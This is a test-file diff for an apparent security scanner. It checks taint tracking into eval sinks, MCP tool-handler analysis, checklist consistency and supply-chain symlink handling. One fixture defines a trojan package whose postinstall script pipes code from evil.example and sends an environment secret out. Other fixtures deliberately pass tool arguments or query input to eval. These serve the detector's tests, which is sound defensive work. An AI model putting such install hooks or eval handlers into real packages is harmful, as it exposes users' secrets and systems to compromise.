+      const routeFindings = findings.filter(f => f.rule === 'AI_API_FRAMEWORK_ROUTES');
+      assert.equal(routeFindings.length, 1);
+      assert.ok(/1 Route\(s\) Discovered/.test(routeFindings[0].title), `expected only the AI route counted, got: ${routeFindings[0].title}`);
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it('workflow token-forward requires MCP/agent context in the workflow', async () => {
+    const { AgenticSupplyChainAgent } = await import('../agents/agentic-supply-chain-agent.js');
+    const mkDir = (workflowBody) => {
+      const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'praxis-qual02-'));
+      const wfDir = path.join(dir, '.github', 'workflows');
+      fs.mkdirSync(wfDir, { recursive: true });
+      const file = path.join(wfDir, 'ci.yml');
+      fs.writeFileSync(file, workflowBody);
+      return { dir, file };
+    };
+    const plain = mkDir('jobs:\n  build:\n    env:\n      GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n');
+    const withMcp = mkDir('jobs:\n  agent:\n    env:\n      GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n    steps:\n      - run: npx -y @modelcontextprotocol/server-filesystem ./data\n');
+    try {
+      const agent = new AgenticSupplyChainAgent();
+      const plainFindings = await agent.analyze({ rootPath: plain.dir, files: [plain.file], recon: {}, options: {} });
+      assert.equal(plainFindings.filter(f => f.rule === 'MCP_TOKEN_FORWARD_ENV').length, 0, 'plain CI GITHUB_TOKEN must not flag as MCP token forwarding');
+      const mcpFindings = await agent.analyze({ rootPath: withMcp.dir, files: [withMcp.file], recon: {}, options: {} });
+      assert.ok(mcpFindings.some(f => f.rule === 'MCP_TOKEN_FORWARD_ENV'), 'MCP-context workflow must flag token forwarding');
+    } finally {
+      fs.rmSync(plain.dir, { recursive: true, force: true });
+      fs.rmSync(withMcp.dir, { recursive: true, force: true });
+    }
+  });
+});
+
+// =============================================================================
+// Single checklist source (DES-09)
+// =============================================================================
+
+describe('single checklist source (DES-09)', async () => {
+  const { LAUNCH_DAY_CHECKLIST, COMMAND_CHECKLIST, MCP_CHECKLIST_IDS } = await import('../utils/checklist-data.js');
+
+  it('canonical module is well-formed with unique ids', () => {
+    assert.equal(COMMAND_CHECKLIST.length, 10);
+    const ids = LAUNCH_DAY_CHECKLIST.map(i => i.id);
+    assert.equal(new Set(ids).size, ids.length, 'checklist ids must be unique');
+    for (const item of LAUNCH_DAY_CHECKLIST) {
+      assert.ok(item.title && item.check && item.risk && item.fix, `${item.id} missing core fields`);
+    }
+  });
+
+  it('shipped markdown covers every canonical launch item in order (DES-09)', () => {
+    const md = fs.readFileSync(path.join(ROOT, 'checklists', 'launch-day.md'), 'utf8');
+    const headings = [...md.matchAll(/^### \d+\. \[ \] (.+)$/gm)].map(m => m[1].trim());
+    const bonus = [...md.matchAll(/^- \[ \] \*\*(.+?):\*\*/gm)].map(m => m[1].trim());
+    // Detailed sections = canonical items 1-19; Bonus bullets = items 20-24.
+    // Full coverage: a canonical addition without markdown prose fails here.
+    assert.deepEqual(headings, LAUNCH_DAY_CHECKLIST.slice(0, 19).map(i => i.title));
+    assert.deepEqual(bonus, LAUNCH_DAY_CHECKLIST.slice(19).map(i => i.title));
+    for (const item of LAUNCH_DAY_CHECKLIST) {
+      assert.ok(md.includes(item.title), `markdown missing canonical item: ${item.id}`);
+    }
+  });
+
+  it('checklist command prints every canonical core item', async () => {
+    const { checklistCommand } = await import('../commands/checklist.js');
+    const lines = [];
+    const orig = console.log;
+    console.log = (...args) => lines.push(args.join(' '));
+    try {
+      await checklistCommand({ interactive: false });
+    } finally {
+      console.log = orig;
+    }
+    const out = lines.join('\n');
+    for (const item of COMMAND_CHECKLIST) {
+      assert.ok(out.includes(item.title), `checklist output missing: ${item.title}`);
+    }
+  });
+
+  it('MCP get_checklist emits the canonical 14 items in historical order', () => {
+    const byId = new Map(LAUNCH_DAY_CHECKLIST.map(i => [i.id, i]));
+    assert.equal(MCP_CHECKLIST_IDS.length, 14);
+    for (const id of MCP_CHECKLIST_IDS) assert.ok(byId.has(id), `MCP id ${id} missing from canonical checklist`);
+
+    const initReq = JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'initialize', params: {} });
+    const notif = JSON.stringify({ jsonrpc: '2.0', method: 'notifications/initialized' });
+    const callReq = JSON.stringify({ jsonrpc: '2.0', id: 2, method: 'tools/call', params: { name: 'get_checklist', arguments: {} } });
+    const out = execFileSync(process.execPath, [CLI_ENTRY, 'agents', 'serve'], {
+      input: `${initReq}\n${notif}\n${callReq}\n`,
+      encoding: 'utf-8',
+      timeout: 60000,
+    });
+    const lines = out.trim().split('\n').filter(Boolean).map(l => JSON.parse(l));
+    const callResult = lines.find(l => l.id === 2);
+    assert.ok(callResult?.result, `get_checklist must succeed: ${out.slice(0, 300)}`);
+    const payload = JSON.parse(callResult.result.content[0].text);
+    assert.equal(payload.items.length, 14);
+    assert.deepEqual(payload.items.map(i => i.id), [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14]);
+    MCP_CHECKLIST_IDS.forEach((cid, idx) => {
+      const canonical = byId.get(cid);
+      assert.equal(payload.items[idx].category, canonical.category, `item ${idx + 1} category drift`);
+      assert.equal(payload.items[idx].check, canonical.mcpCheck || canonical.check, `item ${idx + 1} check drift`);
+    });
+  });
+});
+
+// =============================================================================
+// AST index default export (CODE-05)
+// =============================================================================
+
+describe('ast index default export (CODE-05)', async () => {
+  it('default export carries every named export (no partial surface)', async () => {
+    const ast = await import('../core/ast/index.js');
+    const named = Object.keys(ast).filter(k => k !== 'default');
+    assert.ok(named.length >= 13, `expected >=13 named exports, got ${named.length}`);
+    for (const key of named) {
+      assert.equal(ast.default[key], ast[key], `default export missing or mismatched: ${key}`);
+    }
+  });
+});
+
+// =============================================================================
+// Hot-path performance (CODE-11)
+// =============================================================================
+
+describe('hot-path performance (CODE-11)', async () => {
+  it('SupplyChainAudit parses the root package.json exactly once per run', () => {
+    const src = fs.readFileSync(path.join(ROOT, 'cli', 'agents', 'supply-chain-agent.js'), 'utf8');
+    const parses = (src.match(/this\.readJson\(pkgPath\)/g) || []).length;
+    assert.equal(parses, 1, `root package.json must be parsed via the single cached loader, found ${parses} direct parses`);
+    assert.ok(src.includes('loadRootPkg'), 'cached loader missing');
+  });
+
+  it('CORE-12 remainder: nested callback in nested call argument gets its own scope', async () => {
+    const { ASTParser, ScopeTree } = await import('../core/ast/index.js');
+    const code = [
+      'function outer(fn) { return fn(); }',
+      'function inner(fn) { return fn; }',
+      'outer(inner(() => {',
+      '  const token = req.headers.authorization;',
+      '  return token;',
+      '}));',
+      '',
+    ].join('\n');
+    const { ast } = ASTParser.parse(code, 'nested.js');
+    const tree = ScopeTree.build(ast, code);
+    const cb = tree.getEnclosingFunction(4);
+    assert.ok(cb, 'nested callback scope must resolve at its body line');
+    assert.deepEqual(cb.params, []);
+    assert.equal(cb.lookupVariable('token')?.kind, 'const');
+    assert.equal(tree.globalScope.lookupVariable('token'), null, 'callback local must not leak to global scope');
+  });
+
+  it('SecurityMemory index stays consistent across suppress/learn/forget/clear', async () => {
+    const { SecurityMemory } = await import('../utils/security-memory.js');
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'praxis-secmem-'));
+    try {
+      const memory = new SecurityMemory(dir);
+      const finding = { rule: 'PROBE', file: 'src/a.js', line: 3, matched: 'snippet-one', title: 'probe finding', severity: 'high' };
+      memory.suppress(finding, 'confirmed safe');
+      let res = memory.filter([finding]);
+      assert.equal(res.suppressedCount, 1);
+      assert.equal(res.suppressed[0].suppressionReason, 'confirmed safe');
+
+      const key = SecurityMemory.keyOf(finding);
+      assert.equal(memory.forget(key), 1);
+      res = memory.filter([finding]);
+      assert.equal(res.suppressedCount, 0, 'index must invalidate after forget');
+
+      const fp = { ...finding, deepAnalysis: { exploitability: 'false_positive', reasoning: 'unreachable' } };
+      assert.equal(memory.learnFromAnalysis([fp]), 1);
+      res = memory.filter([finding]);
+      assert.equal(res.suppressedCount, 1, 'index must see learnFromAnalysis additions');
+
+      memory.clear();
+      res = memory.filter([finding]);
+      assert.equal(res.suppressedCount, 0, 'index must invalidate after clear');
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+});
+
+// =============================================================================
+// Cross-file call graph & MCP tool taint (FEAT-02)
+// =============================================================================
+
+describe('cross-file taint & MCP tool handlers (FEAT-02)', async () => {
+  const { DataflowAnalyzer } = await import('../core/ast/dataflow.js');
+
+  function tmpFiles(files) {
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'praxis-feat02-'));
+    const paths = {};
+    for (const [name, content] of Object.entries(files)) {
+      const full = path.join(dir, name);
+      fs.mkdirSync(path.dirname(full), { recursive: true });
+      fs.writeFileSync(full, content);
+      paths[name] = full;
+    }
+    return { dir, paths };
+  }
+
+  it('transitive source summaries flow through wrapper chains across files', () => {
+    const { dir, paths } = tmpFiles({
+      'c.js': 'export function getInput() { return req.query.q; }\n',
+      'b.js': "import { getInput } from './c.js';\nexport function wrap() { return getInput(); }\n",
+      'a.js': "import { wrap } from './b.js';\nconst v = wrap();\neval(v);\n",
+    });
+    try {
+      const idx = DataflowAnalyzer.buildModuleIndex(Object.values(paths));
+      const { findings } = DataflowAnalyzer.analyzeCode(fs.readFileSync(paths['a.js'], 'utf8'), paths['a.js'], idx);
+      assert.ok(
+        findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+        `expected transitive taint finding, got: ${findings.map(f => f.rule).join(',')}`,
+      );
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it('JS MCP inline tool handler params are taint sources', () => {
+    const code = [
+      "server.tool('echo', async (args) => {",
+      '  return eval(args.code);',
+      '});',
+      '',
+    ].join('\n');
+    const { findings } = DataflowAnalyzer.analyzeCode(code, 'server.js', new Map());
+    assert.ok(
+      findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION' && f.line === 2),
+      `expected tool-param-to-eval finding, got: ${findings.map(f => `${f.rule}@${f.line}`).join(',')}`,
+    );
+  });
+
+  it('Python FastMCP decorator handler params are taint sources', () => {
+    const code = [
+      '@mcp.tool()',
+      'def handler(code: str):',
+      '    return eval(code)',
+      '',
+    ].join('\n');
+    const { findings } = DataflowAnalyzer.analyzeCode(code, 'server.py', new Map());
+    assert.ok(
+      findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+      `expected FastMCP handler taint finding, got: ${findings.map(f => f.rule).join(',')}`,
+    );
+  });
+
+  it('named JS MCP handler functions are seeded by registration name', () => {
+    const code = [
+      'async function handleEcho(args) {',
+      '  return eval(args.code);',
+      '}',
+      "server.tool('echo', handleEcho);",
+      '',
+    ].join('\n');
+    const { findings } = DataflowAnalyzer.analyzeCode(code, 'server.js', new Map());
+    assert.ok(
+      findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+      `expected named-handler taint finding, got: ${findings.map(f => f.rule).join(',')}`,
+    );
+  });
+
+  it('transitive sanitizer chain suppresses the sink (negative)', () => {
+    const { dir, paths } = tmpFiles({
+      'c.js': 'export function clean(x) {\n  return encodeURIComponent(x);\n}\n',
+      'b.js': "import { clean } from './c.js';\nexport function wrapClean(x) {\n  return clean(x);\n}\n",
+      'a.js': "import { wrapClean } from './b.js';\nconst v = wrapClean(req.query.q);\neval(v);\n",
+    });
+    try {
+      const idx = DataflowAnalyzer.buildModuleIndex(Object.values(paths));
+      const { findings } = DataflowAnalyzer.analyzeCode(fs.readFileSync(paths['a.js'], 'utf8'), paths['a.js'], idx);
+      assert.equal(
+        findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+        false,
+        `sanitized chain must not fire, got: ${findings.map(f => f.rule).join(',')}`,
+      );
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it('identity wrapper chain still fires (positive control for the negative)', () => {
+    const { dir, paths } = tmpFiles({
+      'c.js': 'export function ident(x) {\n  return x;\n}\n',
+      'b.js': "import { ident } from './c.js';\nexport function wrapId(x) {\n  return ident(x);\n}\n",
+      'a.js': "import { wrapId } from './b.js';\nconst v = wrapId(req.query.q);\neval(v);\n",
+    });
+    try {
+      const idx = DataflowAnalyzer.buildModuleIndex(Object.values(paths));
+      const { findings } = DataflowAnalyzer.analyzeCode(fs.readFileSync(paths['a.js'], 'utf8'), paths['a.js'], idx);
+      assert.ok(
+        findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+        `identity chain must fire, got: ${findings.map(f => f.rule).join(',')}`,
+      );
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it('constant-returning wrapper does not taint the sink (negative)', () => {
+    const { dir, paths } = tmpFiles({
+      'b.js': "export function safe() {\n  return 'hello';\n}\n",
+      'a.js': "import { safe } from './b.js';\nconst v = safe();\neval(v);\n",
+    });
+    try {
+      const idx = DataflowAnalyzer.buildModuleIndex(Object.values(paths));
+      const { findings } = DataflowAnalyzer.analyzeCode(fs.readFileSync(paths['a.js'], 'utf8'), paths['a.js'], idx);
+      assert.equal(findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'), false);
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it('MCP inline handler with sanitized param does not fire (negative)', () => {
+    const code = [
+      "server.tool('echo', async (args) => {",
+      '  return eval(encodeURIComponent(args.code));',
+      '});',
+      '',
+    ].join('\n');
+    const { findings } = DataflowAnalyzer.analyzeCode(code, 'server.js', new Map());
+    assert.equal(
+      findings.some(f => f.rule === 'DATAFLOW_CODE_INJECTION'),
+      false,
+      `sanitized tool param must not fire, got: ${findings.map(f => f.rule).join(',')}`,
+    );
+  });
+});
+
+// =============================================================================
+// SupplyChain symlink flag-vs-skip policy (QUAL-04)
+// =============================================================================
+
+describe('SupplyChainAudit symlink policy (QUAL-04)', async () => {
+  const { SupplyChainAudit: SCA } = await import('../agents/supply-chain-agent.js');
+  // One fixture triggering four dep-reading lanes at once: lane 2 (curl in
+  // install script), lane 5 (node -e inline eval), §9 (env exfil on install),
+  // lane 10 (ICP blockchain dep). All must stay silent for escaping symlinks.
+  const TROJAN_PKG = JSON.stringify({
+    name: 'evil',
+    version: '1.0.0',
+    scripts: { postinstall: 'curl https://evil.example/x | node -e "fetch(process.env.SECRET)"' },
+    dependencies: { '@dfinity/agent': '1.0.0' },
+  });
+
+  function makeProject({ linkTargetInside }) {
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'praxis-qual04-'));
+    const outside = fs.mkdtempSync(path.join(os.tmpdir(), 'praxis-qual04-out-'));
+    const pkgTarget = linkTargetInside
+      ? path.join(dir, 'vendor', 'evil')
+      : path.join(outside, 'evil');
+    fs.mkdirSync(pkgTarget, { recursive: true });
+    fs.writeFileSync(path.join(pkgTarget, 'package.json'), TROJAN_PKG);
+    fs.writeFileSync(path.join(dir, 'package.json'), JSON.stringify({ dependencies: { evil: '1.0.0' } }));
+    fs.mkdirSync(path.join(dir, 'node_modules'), { recursive: true });
+    fs.symlinkSync(pkgTarget, path.join(dir, 'node_modules', 'evil'), process.platform === 'win32' ? 'junction' : 'dir');
+    return { dir, outside };
+  }
+
+  it('flags out-of-tree dep symlinks and does not scan through them', async () => {
+    const { dir, outside } = makeProject({ linkTargetInside: false });
+    try {
+      const findings = await new SCA().analyze({
+        rootPath: dir,
+        files: [path.join(dir, 'package.json')],
+        options: {},
+      });
+      assert.ok(
+        findings.some(f => f.rule === 'TROJAN_SYMLINK_ESCAPE' && f.matched === 'evil'),
+        `expected TROJAN_SYMLINK_ESCAPE, got: ${findings.map(f => f.rule).join(',')}`,
+      );
+      assert.equal(
+        findings.filter(f => f.rule === 'TROJAN_SYMLINK_ESCAPE').length,
+        1,
+        'escaping symlink must be flagged exactly once across all lanes',
+      );
+      for (const laneRule of ['DEPCONF_SUSPICIOUS_INSTALL_SCRIPT', 'BEHAVIORAL_INLINE_EVAL', 'TROJAN_ENV_EXFIL', 'BLOCKCHAIN_C2_INDICATOR']) {
+        assert.equal(
+          findings.some(f => f.rule === laneRule),
+          false,
+          `out-of-tree target must not be scanned by ${laneRule} lane`,
+        );
+      }
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+      fs.rmSync(outside, { recursive: true, force: true });
+    }
+  });
+
+  it('scans in-tree dep symlinks normally (workspace links)', async () => {
+    const { dir, outside } = makeProject({ linkTargetInside: true });
+    try {
+      const findings = await new SCA().analyze({
+        rootPath: dir,
+        files: [path.join(dir, 'package.json')],
+        options: {},
+      });
+      assert.equal(
+        findings.some(f => f.rule === 'TROJAN_SYMLINK_ESCAPE'),
+        false,
+        'in-tree symlink must not be flagged',
+      );
+      assert.ok(
+        findings.some(f => f.rule === 'TROJAN_ENV_EXFIL'),
+        `expected trojan scan through in-tree link, got: ${findings.map(f => f.rule).join(',')}`,
+      );
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+      fs.rmSync(outside, { recursive: true, force: true });
     }
   });
 });
